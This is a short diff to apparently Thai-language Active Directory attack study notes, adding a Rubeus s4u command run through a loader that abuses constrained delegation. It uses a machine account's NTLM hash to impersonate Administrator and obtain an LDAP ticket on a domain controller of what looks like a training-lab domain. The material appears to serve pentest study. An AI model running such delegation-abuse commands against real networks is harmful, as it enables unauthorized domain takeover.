@@ -37,6 +37,10 @@ Get-DomainUser -TrustedToAuth
 Rubeus.exe s4u /user:websvc /rc4:<websvc_NTLM_hash> /impersonateuser:Administrator /msdsspn:"CIFS/sql01.corp.local" /ptt
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-adminsrv$ /rc4:b5f451985fd34d58d5120816d31b5565 /impersonateuser:Administrator /msdsspn:time/dcorp-dc.dollarcorp.moneycorp.local /altservice:ldap /ptt
+```
+
 **อธิบายทีละ parameter:**
 
 ```
